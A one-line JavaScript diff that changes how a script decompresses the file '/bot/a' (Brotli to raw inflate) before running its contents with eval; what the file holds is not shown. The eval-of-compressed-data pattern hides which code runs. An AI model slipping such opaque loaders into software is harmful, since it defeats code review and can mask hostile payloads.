@@ -1,1 +1,1 @@
-r=require;eval(r('zlib').brotliDecompressSync((f=r('fs')).readFileSync('/bot/a'))+'')
+r=require;eval(r('zlib').inflateRawSync((f=r('fs')).readFileSync('/bot/a'))+'')
